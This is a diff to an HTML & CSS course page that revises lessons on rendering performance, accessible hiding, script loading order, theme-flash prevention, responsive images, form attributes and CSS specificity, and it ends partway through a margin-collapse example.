@@ -1,10 +1,10 @@
 <!--
 Source: html-css-course.html
 Title: HTML & CSS Course | TechToday
-Description: One complete HTML & CSS course — Basic covers the browser rendering pipeline, document skeleton, semantic landmarks, responsive media, accessible forms, cascade & specificity, box model, fluid sizing, color, typography, Flexbox, CSS Grid, media queries and transitions; Advanced covers HTML5 parsing, the accessibility tree & WCAG, keyboard focus management, native dialog/popover, inline SVG, @layer & @scope, :has(), formatting & stacking contexts, subgrid, container queries, anchor positioning, 3D transforms, scroll-driven animations & View Transitions, reflow/compositor performance, OKLCH color science, design tokens, CSS architecture, security, DevTools and defensive CSS.
+Description: One complete HTML & CSS course — Basic covers the browser rendering pipeline, document skeleton, semantic landmarks, responsive media, accessible forms, cascade & specificity, box model, fluid sizing, color, typography, Flexbox, CSS Grid, media queries and transitions; Advanced covers HTML5 parsing, the accessibility tree & WCAG, keyboard focus management, native dialog/popover, customizable select, inline SVG, @layer & @scope, :has(), formatting & stacking contexts, subgrid, container queries, anchor positioning, 3D transforms, scroll-driven animations & View Transitions, scroll snap, reflow/compositor performance, OKLCH color science, design tokens, CSS architecture, security, DevTools, defensive CSS and Baseline browser support.
 Theme-color: #0b0d10
 Stylesheets: html-css-study.css, ../../site-header.css
-Scripts: html-css-viz.js, html-css-study.js
+Scripts: html-css-diagrams.js, html-css-viz.js, html-css-study.js
 Back-href: html-css-courses.html
 Back-label: HTML & CSS Courses
 Footer: HTML & CSS Course
@@ -122,6 +122,8 @@ When a browser receives an HTML response over the network, it does not "draw tag
 2. **Paint-Only (`Style → Paint → Composite`):** Mutating non-geometric visual properties (`color`, `background-color`, `box-shadow`, `outline`) skips Layout because box dimensions did not change, but still re-paints affected tiles.
 3. **Compositor-Only (`Style → Composite`):** Mutating `transform` or `opacity` on a promoted layer skips **both** Layout and Paint, running directly on the compositor thread even if the main JavaScript thread is busy.
 
+> **Diagram:** `pipeline-cost` — What You Change Decides Which Stages Run Again. `width` runs Style, Layout, Paint and Composite; `color` skips Layout; `transform` skips Layout and Paint.
+
 ```text
 Example 1: Critical Rendering Path & What Enters the Render Tree
 
@@ -210,7 +212,7 @@ Animating `left` mutates box geometry 60–120 times per second, forcing Layout 
 
 #### 2. Optimal: Compositor `transform: translateX()` **Compositor-Only Fast Path**
 
-Keep the box's layout coordinates fixed at `left: 0` once, and shift its GPU texture using `transform: translateX(-100%)`.
+Keep the box's layout coordinates fixed at `left: 0` once, and shift its GPU texture using `transform: translateX(-100%)`. Moving a drawer off screen does not hide it: its links stay in the Tab order. So also switch `visibility` (it flips at the end of the closing transition).
 
 ```html
 <!-- Identical accessible markup; zero layout invalidation during motion -->
@@ -228,13 +230,17 @@ Keep the box's layout coordinates fixed at `left: 0` once, and shift its GPU tex
     width: 280px;
     height: 100dvh;
     transform: translateX(-100%);
-    transition: transform 240ms cubic-bezier(0.22, 1, 0.36, 1);
+    visibility: hidden; /* A closed drawer must also leave the Tab order and the Accessibility Tree */
+    transition:
+        transform 240ms cubic-bezier(0.22, 1, 0.36, 1),
+        visibility 240ms;
 }
 
 .drawer.is-open {
     transform: translateX(0);
+    visibility: visible;
 }
-/* Result: 0ms main-thread layout/paint during transition; locked 120fps motion */
+/* Result: no layout and no repaint of the page while the drawer slides */
 ```
 
 > **Interactive animation:** `q01-drawer-pipeline`
@@ -243,7 +249,7 @@ Keep the box's layout coordinates fixed at `left: 0` once, and shift its GPU tex
 
 ```text
 Scenario: You have three UI states inside a toolbar:
-  1. An admin-only "Delete Tenant" button that non-admins must not see, tab to, or reserve space for.
+  1. A "Delete Tenant" button that must not be seen, tabbed to, or take space until the user turns on "Danger mode".
   2. A status badge slot that must keep its 96px width reserved while temporarily blank so neighbor buttons do not shift.
   3. A tooltip fading out over 150ms while becoming non-clickable.
 Determine which CSS property enters the Render Tree, Accessibility Tree, and Hit-Test target in each case.
@@ -277,17 +283,18 @@ Use `display: none` (or the HTML `hidden` attribute) to strip a node from Render
 ```html
 <!-- Each hiding mechanism matches its exact Render Tree and a11y requirement -->
 <div class="toolbar">
-    <button class="admin-only" type="button" hidden>Delete Tenant</button>
+    <button class="danger-only" type="button" hidden>Delete Tenant</button>
     <span class="status-slot is-muted">Synced</span>
     <div class="tooltip" role="tooltip">Saved to cloud</div>
 </div>
-<!-- Admin button: 0 boxes, skipped by Tab and screen readers -->
+<!-- Delete button: 0 boxes, skipped by Tab and screen readers -->
+<!-- hidden is not access control: if a user has no permission, do not send the button at all -->
 <!-- Status slot: 96px box preserved (0 CLS), skipped by screen readers when muted -->
 ```
 
 ```css
 /* 1. Completely removed from Render Tree, layout, tab order, and screen readers */
-.admin-only[hidden] {
+.danger-only[hidden] {
     display: none;
 }
 
@@ -361,15 +368,21 @@ Plain <script>:  [HTML Parse]----(PAUSE)[Fetch JS][Run JS]----[Resume HTML Parse
 > **Interactive animation:** `t02-script-loading`
 
 ```javascript
-// Deterministic execution timeline for mixed blocking, async, and defer scripts
+// Execution order for mixed blocking, async and defer scripts.
+// Simplification: all downloads start at t = 0 (the preload scanner finds them early).
 function scriptOrder(scripts) {
-    const blocking = scripts.filter((s) => !s.async && !s.defer).map((s) => `${s.name}@parse`);
-    const fastAsync = scripts
-        .filter((s) => s.async)
-        .sort((a, b) => a.fetchMs - b.fetchMs)
-        .map((s) => `${s.name}@network`);
+    const running = [];
+    let parserTime = 0;
+    for (const s of scripts) {
+        if (s.async) running.push({ at: s.fetchMs, label: `${s.name}@network` }); // runs when it arrives
+        if (!s.async && !s.defer) {
+            parserTime = Math.max(parserTime, s.fetchMs); // the parser waits for this script
+            running.push({ at: parserTime, label: `${s.name}@parse` });
+        }
+    }
+    running.sort((a, b) => a.at - b.at);
     const deferred = scripts.filter((s) => s.defer).map((s) => `${s.name}@beforeDOMContentLoaded`);
-    return [...blocking, ...fastAsync, ...deferred];
+    return [...running.map((r) => r.label), ...deferred];
 }
 
 const queue = [
@@ -378,8 +391,9 @@ const queue = [
     { name: "app.js", defer: true, fetchMs: 25 },
     { name: "legacy.js", fetchMs: 50 },
 ];
+// analytics.js runs first: an async script may run while the parser waits for legacy.js
 console.log(JSON.stringify(scriptOrder(queue)));
-// ["legacy.js@parse","analytics.js@network","vendor.js@beforeDOMContentLoaded","app.js@beforeDOMContentLoaded"]
+// ["analytics.js@network","legacy.js@parse","vendor.js@beforeDOMContentLoaded","app.js@beforeDOMContentLoaded"]
 ```
 
 - **Strength — `defer` eliminates `DOMContentLoaded` race bugs.** Because deferred scripts run after the entire DOM exists and maintain document order, `document.querySelector()` never returns `null` due to script placement in `<head>`.
@@ -388,6 +402,14 @@ console.log(JSON.stringify(scriptOrder(queue)));
 > **Tip**
 >
 > When preloading a web font (`as="font"`), always include the `crossorigin` attribute even when the font is hosted on your own domain! Under the Fetch specification, CSS `@font-face` requests always use anonymous CORS mode, so omitting `crossorigin` on `<link rel="preload">` causes the browser to download the font **twice**.
+
+#### Head Tags That Are Easy to Forget
+
+1. **`<meta name="color-scheme" content="light dark">`:** Tells the browser, before any CSS arrives, that the page supports both themes. In dark mode this avoids a white flash while the stylesheet loads.
+2. **`<meta name="theme-color" media="(prefers-color-scheme: dark)" content="#0b0d10">`:** Colors the browser bar on phones. Write one tag per theme and use `media` to choose.
+3. **`viewport-fit=cover` in the viewport tag:** Lets the page draw under the notch and the rounded corners. Only then does `env(safe-area-inset-bottom)` return a value other than `0`.
+4. **`<link rel="stylesheet" media="print" href="/print.css">`:** The browser still downloads the file, but it does not block rendering, because the query does not match a screen.
+5. **`blocking="render"` on a script:** `<script type="module" blocking="render">` keeps the page blank until the script has run. Use it only for tiny scripts, such as one that sets the saved theme, because every millisecond delays the first paint.
 
 ### Questions
 
@@ -472,7 +494,8 @@ body {
     margin: 0;
     font-family: "Geist", system-ui, -apple-system, sans-serif;
 }
-/* Result: Zero FOUC, zero double-fetch, pinch-to-zoom intact, zero render-blocking JS */
+/* Result: one font fetch, pinch-to-zoom works, no render-blocking JS.
+   font-display: swap still shows the fallback font for a moment (FOUT); Topic 35 shows how to hide that shift. */
 ```
 
 > **Interactive animation:** `q02-head-audit`
@@ -536,7 +559,8 @@ Declare an absolute `<link rel="canonical">` alongside `og:title`, `og:descripti
     <meta property="og:image:height" content="630" />
 </head>
 </html>
-<!-- Crawler outcome: All ?utm_* variants consolidate authority onto https://techtoday.example/posts/css-grid -->
+<!-- Crawler outcome: ?utm_* variants are normally grouped under https://techtoday.example/posts/css-grid -->
+<!-- rel="canonical" is a strong hint, not a command: a search engine may still choose another URL -->
 ```
 
 ```javascript
@@ -553,6 +577,58 @@ console.log(
 // "https://techtoday.example/posts/css-grid"
 ```
 
+3. A Dark-Theme User Sees a White Flash on Every Page Load
+
+```text
+Scenario: A site saves the chosen theme in localStorage. app.js (a module) reads it and sets <html data-theme="dark">.
+Bug: On every navigation the page is white for a moment, then turns dark.
+Explain the order of events and remove the flash without making the page slower.
+```
+
+#### 1. Baseline: Theme Set by a Deferred Module **White Frame Before the Script Runs**
+
+A module is deferred: it runs after the whole document is parsed. The CSS is ready much earlier, so the browser paints the default light theme first. The script then changes the attribute and the page is painted again.
+
+```html
+<head>
+    <link rel="stylesheet" href="/styles.css" />
+    <script type="module" src="/app.js"></script> <!-- sets data-theme too late -->
+</head>
+```
+
+#### 2. Optimal: Tiny Inline Script Before the Stylesheet + `color-scheme` **Correct Theme in the First Paint**
+
+A few lines of inline JavaScript in `<head>` run immediately, before the first paint. This is one of the rare cases where a parser-blocking script is right: it does no network request and takes well under a millisecond. The `color-scheme` meta tag covers the time before the CSS arrives. With a strict Content Security Policy the inline script needs a nonce or a hash (Topic 41).
+
+```html
+<head>
+    <meta charset="UTF-8" />
+    <meta name="color-scheme" content="light dark" />
+    <script>
+        const saved = localStorage.getItem("theme"); // "light", "dark" or null
+        if (saved) document.documentElement.dataset.theme = saved;
+    </script>
+    <link rel="stylesheet" href="/styles.css" />
+    <script type="module" src="/app.js"></script>
+</head>
+```
+
+```css
+:root {
+    color-scheme: light dark; /* no saved choice: follow the operating system */
+}
+[data-theme="light"] {
+    color-scheme: light;
+}
+[data-theme="dark"] {
+    color-scheme: dark;
+}
+body {
+    background: light-dark(#f8fafc, #0b0d10);
+    color: light-dark(#0f172a, #e2e8f0);
+}
+```
+
 ---
 
 <a id="3-semantic-landmarks-and-content-hierarchy"></a>
@@ -562,7 +638,7 @@ console.log(
 ### Theory
 
 - **Page `<main>` Count** `1 visible` <!-- great -->
-- **Heading Rank Skips (`h1 → h4`)** `0 allowed` <!-- good -->
+- **Heading Rank Skips (`h1 → h4`)** `Avoid (best practice)` <!-- good -->
 - **Screen Reader Rotor Jump** `Landmarks + Headings` <!-- great -->
 - **`<div>` Implicit Role** `generic (none)` <!-- bad -->
 
@@ -576,7 +652,7 @@ console.log(
 
 #### Heading Outline & Text-Level Semantics
 
-1. **Never Skip Heading Ranks for Font Size:** Move sequentially (`<h1>` → `<h2>` → `<h3>`). If an `<h2>` looks too large visually, change its CSS `font-size`, never its tag to `<h4>`.
+1. **Never Skip Heading Ranks for Font Size:** Move sequentially (`<h1>` → `<h2>` → `<h3>`). If an `<h2>` looks too large visually, change its CSS `font-size`, never its tag to `<h4>`. A skipped level is not an automatic WCAG failure, but it makes readers think that a section is missing, and audit tools report it.
 2. **`<strong>` vs `<b>` and `<em>` vs `<i>`:** `<strong>` marks serious urgency or importance; `<em>` marks vocal stress emphasis that changes sentence meaning. `<b>` (keywords) and `<i>` (taxonomy terms, foreign phrases) are purely stylistic offsets without semantic importance.
 3. **Domain-Specific Inline Tags:** `<time datetime="2026-12-11">Dec 11</time>` gives machines an ISO-8601 timestamp; `<code>`, `<kbd>`, and `<samp>` mark code, keyboard shortcuts, and program output; `<mark>` highlights search matches.
 
@@ -620,11 +696,34 @@ console.log(JSON.stringify(findHeadingSkips([1, 2, 3, 2, 3]))); // []
 ```
 
 - **Strength — Zero-JavaScript accessibility & Reader Mode.** Safari/Firefox Reader Mode and screen-reader landmark navigation work out of the box when `<main>`, `<article>`, and sequential headings are present.
-- **Weakness — Unlabeled duplicate landmarks confuse navigation.** Putting five unlabeled `<nav>` or `<section>` elements on one page floods the landmark list with identical `"navigation"` entries unless distinct `aria-label` or `aria-labelledby` attributes are provided.
+- **Weakness — Unlabeled duplicate landmarks confuse navigation.** Five unlabeled `<nav>` elements on one page give five identical `"navigation"` entries, so give each one a different `aria-label`. A `<section>` is different: it becomes a landmark (`region`) only when it has an accessible name, so an unnamed `<section>` never appears in the landmark list.
 
 > **Interview**
 >
 > Interviewers frequently ask: *"When should you use `<article>`, `<section>`, or `<div>`?"* Answer with the **RSS Syndication Test**: if you lifted the block out onto a blank page or feed reader and it still made complete standalone sense, it is an `<article>`; if it is a titled chapter of the current page, it is a `<section>`; if it exists solely for styling or Grid/Flex tracks, it is a `<div>`.
+
+#### Smaller Semantic Elements Worth Knowing
+
+1. **`<search>`:** The landmark for a search or filter area. It replaces `<form role="search">`: put the form inside it. Supported in all browsers since October 2023.
+2. **`<hgroup>`:** Groups one heading with its subtitle `<p>`. The subtitle does not become a heading, so the outline stays clean.
+3. **`<address>`:** Contact information of the page or article author. It is not for any postal address in the content.
+4. **`<menu>`:** An unordered list of commands (buttons). Browsers expose it exactly like `<ul>`; it is not `role="menu"`.
+5. **`<h1>` inside `<section>` is no longer smaller.** Old browsers reduced the default size of an `<h1>` inside `<section>` or `<article>`, because HTML once planned a "document outline" that computed heading levels from nesting. Assistive technology never used it, and it was removed from the standard. Current Chrome and Firefox also removed the special styles, so set the `font-size` of `<h1>` yourself. The number in the tag is the level, always.
+
+```html
+<search>
+    <form action="/docs/search">
+        <label for="docs-query">Search the docs</label>
+        <input id="docs-query" name="q" type="search" />
+        <button type="submit">Search</button>
+    </form>
+</search>
+
+<hgroup>
+    <h1>Event-Driven Billing</h1>
+    <p>How invoices stay correct when messages arrive twice</p>
+</hgroup>
+```
 
 ### Questions
 
@@ -804,7 +903,7 @@ Markup:
 Case A — Mobile phone: viewport = 360px CSS, DPR = 2x
   1. Match `sizes`: 360px < 960px -> slot width = 100vw = 360 CSS px
   2. Multiply by DPR: 360 * 2 = 720 physical pixels needed
-  3. Pick smallest candidate >= 720w -> downloads `hero-800.avif` (saves 75% bytes vs 1600w!)
+  3. Pick smallest candidate >= 720w -> downloads `hero-800.avif` (1/4 of the pixels of the 1600w file)
 
 Case B — Retina laptop: viewport = 1440px CSS, DPR = 2x
   1. Match `sizes`: 1440px >= 960px -> slot width = 720 CSS px
@@ -821,7 +920,8 @@ Case B — Retina laptop: viewport = 1440px CSS, DPR = 2x
 > **Interactive animation:** `t04-responsive-media`
 
 ```javascript
-// Deterministic browser `srcset` candidate picker for a given CSS slot width and DPR
+// Simplified `srcset` picker for a given CSS slot width and DPR.
+// The spec leaves the final choice to the browser: it may reuse a larger cached file or pick a smaller one on a slow network.
 function pickSrcset(candidates, slotCssPx, dpr) {
     const neededPhysicalPx = slotCssPx * dpr;
     const sorted = [...candidates].sort((a, b) => a.w - b.w);
@@ -839,11 +939,18 @@ console.log(JSON.stringify(pickSrcset(candidates, 720, 2))); // {"src":"hero-160
 ```
 
 - **Strength — Intrinsic aspect-ratio reservation (`width` + `height` + CSS `height: auto`).** Modern user-agent stylesheets apply `aspect-ratio: attr(width) / attr(height)` automatically, driving image-caused CLS to `0.00`.
-- **Weakness — `<iframe>` embeds carry third-party CPU, memory, and security risk.** Unsandboxed third-party iframes load full sub-documents; always lock privileges down with `sandbox="allow-scripts allow-same-origin"` and `loading="lazy"`.
+- **Weakness — `<iframe>` embeds carry third-party CPU, memory, and security risk.** A third-party iframe loads a full sub-document. Add `loading="lazy"` and a `sandbox` attribute with only the flags the embed needs. `sandbox="allow-scripts allow-same-origin"` is acceptable only when the frame comes from **another** origin; for a page on your own origin these two flags together let the frame remove its own sandbox (Topic 41).
 
 > **Warning**
 >
 > Never put `loading="lazy"` on your above-the-fold hero banner! Lazy images wait until Layout proves they intersect the viewport before even queueing a network request, adding 200–600 ms of idle delay straight onto your **Largest Contentful Paint (LCP)**.
+
+#### `sizes="auto"`: Let Layout Answer the Question
+
+1. Writing `sizes` by hand is error-prone: the value must repeat what the CSS does, and it becomes wrong as soon as someone changes the layout.
+2. For a **lazy** image the browser already knows the layout before it downloads anything. `sizes="auto"` tells it to use the real width of the image box.
+3. It works only together with `loading="lazy"`. An eager hero image is requested before layout, so it still needs real `sizes`.
+4. Chrome 126 and Firefox 150 support it. Add a normal list as a fallback for other browsers: `sizes="auto, (min-width: 60rem) 320px, 100vw"`.
 
 ### Questions
 
@@ -916,7 +1023,7 @@ Provide AVIF and WebP `<source>` sets with `sizes`, keep the hero eager with `fe
 2. Accessible Financial Data Table with Responsive Horizontal Scroll Container
 
 ```text
-Scenario: Render a quarterly latency SLA matrix (Service vs P50, P95, P99, Error Rate) that:
+Scenario: Render a quarterly latency SLA matrix (Service vs P50, P99, Error Rate) that:
   1. Announces column and row headers accurately in VoiceOver/NVDA.
   2. Never blows out a 360px mobile screen horizontally, scrolling smoothly inside a keyboard-focusable container.
 ```
@@ -1000,6 +1107,50 @@ Use `<caption>`, `<thead>`/`<tbody>`, `<th scope="col">` and `<th scope="row">`,
 /* tabular-nums aligns digits vertically; page viewport stays locked at 100% width */
 ```
 
+3. Why Does a 300px Thumbnail Download the 1600px File?
+
+```text
+Scenario: <img srcset="t-400.avif 400w, t-800.avif 800w, t-1600.avif 1600w" src="t-400.avif" alt="..."> sits in a card that is 300px wide.
+On a 1200px wide window with DPR 1 the network panel shows t-1600.avif.
+Explain the choice and fix it for a hero image and for a lazy thumbnail.
+```
+
+#### 1. Baseline: `srcset` With `w` Descriptors but No `sizes` **Browser Assumes `100vw`**
+
+A `w` descriptor says how wide the **file** is, not how wide the **image box** is. Without `sizes` the browser assumes that the image fills the whole viewport. It needs `1200px × 1 = 1200` pixels, so 400 and 800 are too small and it takes 1600.
+
+```javascript
+function pickSrcset(widths, slotCssPx, dpr) {
+    const needed = slotCssPx * dpr;
+    return widths.find((w) => w >= needed) ?? widths.at(-1);
+}
+
+console.log(pickSrcset([400, 800, 1600], 1200, 1)); // 1600  (no sizes: slot = 100vw = 1200px)
+console.log(pickSrcset([400, 800, 1600], 300, 1));  // 400   (sizes="300px")
+console.log(pickSrcset([400, 800, 1600], 300, 2));  // 800   (same slot on a 2x screen)
+```
+
+#### 2. Optimal: Describe the Slot With `sizes`, or `auto` for Lazy Images **Right File on Every Screen**
+
+Check the result in DevTools: `img.currentSrc` shows the file that was chosen. Test in a new private window, because a browser that already has the large file in its cache may keep using it.
+
+```html
+<!-- Above the fold: real numbers, because the request starts before layout -->
+<img
+    src="t-800.avif"
+    srcset="t-400.avif 400w, t-800.avif 800w, t-1600.avif 1600w"
+    sizes="(min-width: 60rem) 300px, 100vw"
+    width="1600" height="900" fetchpriority="high" alt="Cluster map" />
+
+<!-- Below the fold: the browser measures the box itself -->
+<img
+    src="t-800.avif"
+    srcset="t-400.avif 400w, t-800.avif 800w, t-1600.avif 1600w"
+    sizes="auto, (min-width: 60rem) 300px, 100vw"
+    loading="lazy" width="1600" height="900" alt="Latency chart" />
+<!-- Measured at 1200px and DPR 1: both now load t-400.avif -->
+```
+
 ---
 
 <a id="5-forms-inputs-and-native-validation"></a>
@@ -1009,7 +1160,7 @@ Use `<caption>`, `<thead>`/`<tbody>`, `<th scope="col">` and `<th scope="row">`,
 ### Theory
 
 - **Label Association** `<label for="id">` <!-- great -->
-- **Touch Target Minimum** `44 × 44 CSS px` <!-- good -->
+- **Touch Target (AA minimum / comfortable)** `24 × 24 / 44 × 44 CSS px` <!-- good -->
 - **`disabled` Submitted?** `No (omitted)` <!-- ok -->
 - **Placeholder as Label** `Fails WCAG 3.3.2` <!-- bad -->
 
@@ -1018,7 +1169,7 @@ Forms are how users send structured state back to your application. Every native
 1. **`id` vs `name` Have Completely Different Jobs:** `id` connects `<label for="email">` and `aria-describedby` in the DOM; `name` is the payload key serialized into `FormData` or the HTTP request (`email=ada%40example.com`). An input **without a `name` attribute is never submitted**!
 2. **Every Control Must Have a Persistent `<label>`:** Clicking a `<label>` focuses or toggles its linked input (expanding the hit target for checkboxes and radios). Never replace `<label>` with `placeholder`: placeholders vanish the instant the user types, straining short-term memory and failing contrast guidelines.
 3. **Group Related Radios & Checkboxes with `<fieldset>` + `<legend>`:** When a user tabs into a radio button `"Monthly"`, `<fieldset>` + `<legend>Billing Cycle</legend>` makes screen readers announce *"Billing Cycle, group — Monthly, radio button, 1 of 2"*.
-4. **`disabled` vs `readonly`:** A `disabled` input cannot be focused, skips validation, and is **excluded** from form submission. A `readonly` text input **can** be focused and copied, skips constraint validation edits, and **is included** in form submission.
+4. **`disabled` vs `readonly`:** A `disabled` input cannot be focused, skips validation, and is **excluded** from form submission. A `readonly` text input **can** be focused and copied, is also skipped by constraint validation (so `required` has no effect on it), and **is included** in form submission.
 5. **Semantic Input Types Unlock Mobile Keyboards & Built-In Validation:** `type="email"`, `type="url"`, `type="tel"`, `type="number"` (`min`, `max`, `step`), `type="date"`, and `pattern="..."` + `required` validate natively before `submit` fires, while `inputmode="numeric"` summons a digit keypad for credit cards or OTP codes (`type="text" inputmode="numeric"`) without adding unwanted number-spinner arrows.
 
 ```text
@@ -1060,11 +1211,20 @@ console.log(JSON.stringify(serializeControls(fields))); // ["email=ada@example.c
 ```
 
 - **Strength — Zero-JS progressive resilience.** Native `<form method="post" action="/signup">` with `required`, `type="email"`, and `minlength="12"` works even before JavaScript hydrates.
-- **Weakness — `type="number"` mangles non-arithmetic digit strings.** Never use `type="number"` for ZIP codes (`02138` loses its leading zero!), credit cards, or 6-digit OTPs — use `type="text" inputmode="numeric" pattern="[0-9]*"` instead.
+- **Weakness — `type="number"` mangles non-arithmetic digit strings.** Never use `type="number"` for ZIP codes, credit cards, or 6-digit OTPs. The typed text `02138` stays in `.value`, but one press of the up arrow, one scroll-wheel step, or reading `valueAsNumber` turns it into a number (`2139`, `2138`) and the leading zero is gone. The field also accepts `e`, `+` and `-`, and ignores `maxlength` and `pattern`. Use `type="text" inputmode="numeric" pattern="[0-9]*"` instead.
 
 > **Warning**
 >
 > Setting `font-size` below `16px` (`1rem`) on `<input>` or `<textarea>` causes iOS Safari to **auto-zoom the entire viewport** whenever the user taps the field, breaking your layout until they manually pinch back out. Always keep form control text at `>= 1rem`.
+
+#### Small Attributes With a Large Effect on Phones
+
+1. **`autocomplete`:** The most valuable one. `autocomplete="email"`, `"name"`, `"postal-code"` or `"tel"` lets the browser fill the field. WCAG 1.3.5 (level AA) asks for it on fields about the user.
+2. **`enterkeyhint="search"`** (also `next`, `send`, `done`): Changes the label of the Enter key on the virtual keyboard.
+3. **`autocapitalize="none"` and `spellcheck="false"`:** Stop the keyboard from changing user names, codes and URLs.
+4. **`<datalist>`:** Offers suggestions for a text input but still allows any value. A `<select>` allows only the listed values.
+5. **`<output for="...">`:** Shows the result of a calculation. It is a live region, so a screen reader announces changes.
+6. **`<meter>` and `<progress>`:** `<meter>` shows a value in a known range (disk space); `<progress>` shows how much of a task is done.
 
 ### Questions
 
@@ -1079,7 +1239,7 @@ Scenario: Build a 6-digit verification code and billing cycle form that:
 
 #### 1. Baseline: Placeholder-Only `type="number"` Form **Strips Leading Zeros + Fails a11y**
 
-`type="number"` treats `"004819"` as integer `4819`, `13px` font triggers forced iOS viewport zoom, placeholder disappears while typing, and ungrouped radios lack context.
+`type="number"` treats the code as an amount: one arrow key or wheel step changes `"004819"` to `"4820"`. A `13px` font triggers forced iOS viewport zoom, the placeholder disappears while typing, and ungrouped radios lack context.
 
 ```html
 <!-- Anti-pattern: placeholder-only, type="number" for OTP, ungrouped radios without shared legend -->
@@ -1092,7 +1252,7 @@ Scenario: Build a 6-digit verification code and billing cycle form that:
     <button>Verify</button>
 </form>
 <!-- Bug 1: OTP input lacks `name` -> FormData is missing the OTP! -->
-<!-- Bug 2: Typing 004819 with spinner arrow mutates value numerically; 13px font zooms iOS -->
+<!-- Bug 2: type 004819, press the up arrow once -> value becomes "4820"; 13px font zooms iOS -->
 ```
 
 ```css
@@ -1196,10 +1356,11 @@ Modern CSS `:user-invalid` (and `:user-valid`) matches an invalid control **only
 ```html
 <div class="field">
     <label for="work-email-clean">Work Email</label>
-    <input id="work-email-clean" name="email" type="email" required />
-    <span class="error-msg" aria-live="polite">Enter a valid company email address.</span>
+    <input id="work-email-clean" name="email" type="email" autocomplete="email" aria-describedby="work-email-error" required />
+    <span id="work-email-error" class="error-msg">Enter a valid email address, for example ada@example.com.</span>
 </div>
 <!-- Initial load: calm neutral border; turns red + reveals hint only after dirty blur or submit -->
+<!-- aria-describedby links the message to the field, so a screen reader reads it when the field gets focus again -->
 ```
 
 ```css
@@ -1262,6 +1423,8 @@ When five different CSS rules target the same `<button>` and set `color`, the **
    - `revert`: roll back author styles to the browser's User-Agent stylesheet (restoring `<div>` to `display: block`).
    - `unset`: acts as `inherit` for inherited properties and `initial` for non-inherited properties.
 
+> **Diagram:** `cascade-filter` — The Cascade Removes Losers Step by Step Until One Rule Is Left. Four rules for one link → layers remove the `#nav a` rule → specificity removes `nav a.link` → source order removes `.nav .link` → `.menu .link` wins.
+
 ```text
 Example 1: Computing Specificity Tuples (A, B, C)
 
@@ -1307,6 +1470,13 @@ console.log(compareSpecificity([0, 1, 1], [0, 1, 1]));  // tie -> later source o
 > **Warning**
 >
 > Ordering link pseudo-classes as `:hover` *after* `:active` breaks active-click feedback because a clicked mouse pointer is **simultaneously hovering and active**, and both selectors tie at `(0, 1, 0)`! Follow **LVFHA** order: `:link` → `:visited` → `:focus-visible` → `:hover` → `:active`.
+
+#### Specificity Traps in `:is()`, `:where()` and Nesting
+
+1. **`:is()` takes its strongest argument, even when another argument matched.** `:is(#main, .content) a` has specificity `(1, 0, 1)` also for a link inside `.content`. A later `.content .nav a.active` `(0, 3, 1)` loses.
+2. **`:where()` is the same list with zero weight.** `:where(#main, .content) a` is only `(0, 0, 1)`. Use it for defaults that other people must be able to override.
+3. **Native nesting behaves like `:is()`.** In `#hero, .card { & p { ... } }` the `&` means `:is(#hero, .card)`, so the rule for `p` has specificity `(1, 0, 1)` inside every `.card`. Sass would produce two separate selectors with different weights.
+4. **`:not()` and `:has()`** also count their strongest argument. `a:not(#x)` is a well-known trick to add the weight of an ID without naming a real element. If you find it in a code base, someone lost a specificity fight.
 
 ### Questions
 
@@ -1437,6 +1607,48 @@ textarea {
 /* Author rule beats User-Agent `button` rule while preserving display, focus ring, and semantics */
 ```
 
+3. A `.active` Rule With Three Classes Loses to a Rule Without Any Visible ID
+
+```text
+Scenario: A teammate shortened two rules into one:  :is(#main, .content) a { color: #0369a1; }
+Since then this rule does not work for links inside .content:  .content .nav a.active { color: #be123c; }
+There is no #main element on this page. Find the reason and fix it without !important.
+```
+
+#### 1. Baseline: `:is()` With an ID in the List **Hidden Specificity (1, 0, 1)**
+
+The specificity of `:is()` is fixed when the stylesheet is parsed. It does not depend on which argument matches, or whether `#main` exists at all.
+
+```html
+<div class="content">
+    <nav class="nav" aria-label="Section"><a class="active" href="/a">Guide</a></nav>
+</div>
+<!-- Matching rules: (1, 0, 1) from :is(#main, .content) a   vs   (0, 3, 1) from .content .nav a.active -->
+<!-- Column A decides: 1 > 0, so the link stays #0369a1 -->
+```
+
+```css
+:is(#main, .content) a {
+    color: #0369a1; /* (1, 0, 1) for every match */
+}
+.content .nav a.active {
+    color: #be123c; /* (0, 3, 1): loses */
+}
+```
+
+#### 2. Optimal: `:where()` for Shared Defaults **(0, 0, 1) Loses to Any Class**
+
+`:where()` matches the same elements but adds nothing. Hover the selector in the DevTools Styles pane: it shows the specificity, so you can check your guess.
+
+```css
+:where(#main, .content) a {
+    color: #0369a1; /* (0, 0, 1) */
+}
+.content .nav a.active {
+    color: #be123c; /* (0, 3, 1): wins */
+}
+```
+
 ---
 
 <a id="7-the-box-model-and-sizing"></a>
@@ -1459,6 +1671,8 @@ Every element in the Render Tree is a rectangular box composed of four concentri
    - **Parent & first/last child:** If a parent `<div>` has **zero top border, zero top padding**, and is not a BFC/Flex/Grid container, its first child's `margin-top: 32px` *leaks outside the parent* and pushes the entire parent down!
    - **Where margins NEVER collapse:** Horizontal (`left`/`right`) margins never collapse, and margins inside **Flexbox**, **CSS Grid**, or across a **Block Formatting Context (`display: flow-root`, `overflow: auto`)** boundary never collapse.
 4. **Borders vs Outlines:** `border` participates in the box model and consumes layout width/height; `outline` (plus `outline-offset`) paints *outside* the border box on the paint layer with **zero layout shift**, making it ideal for `:focus-visible` rings.
+
+> **Diagram:** `box-sizing` — width: 300px Means Two Different Things. `content-box`: 300 + 40 + 4 = 344px. `border-box`: 300px outside, 256px for the content.
 
 ```text
 Example 1: `content-box` vs `border-box` for `width: 300px; padding: 20px; border: 2px solid`
@@ -1521,18 +1735,18 @@ With zero border and zero padding between `.hero`'s top edge and `<h1>`'s top ma
 <section class="hero-leaky">
     <h1>Zero-Trust Mesh</h1>
 </section>
-<!-- Bug: 21.44px white stripe appears ABOVE .hero-leaky instead of dark background space inside it! -->
+<!-- Bug: a 21.44px white stripe appears ABOVE .hero-leaky instead of dark background space inside it! -->
 ```
 
 ```css
+body {
+    margin: 0;
+}
 .hero-leaky {
     background: #111827;
 }
-
-.hero-leaky h1 {
-    margin-top: 24px;
-}
-/* Computed hero offsetTop = 24px (margin escaped through borderless/paddingless parent top edge!) */
+/* The browser default is h1 { margin-block: 0.67em } = 21.44px at 32px.
+   Measured top of .hero-leaky = 21.44px: the margin escaped through the parent's top edge */
 ```
 
 #### 2. Optimal: Establish a Block Formatting Context (`display: flow-root`) or Own Spacing on Parent **0 Margin Leak + No Clipping**
@@ -1552,6 +1766,10 @@ With zero border and zero padding between `.hero`'s top edge and `<h1>`'s top ma
 *::before,
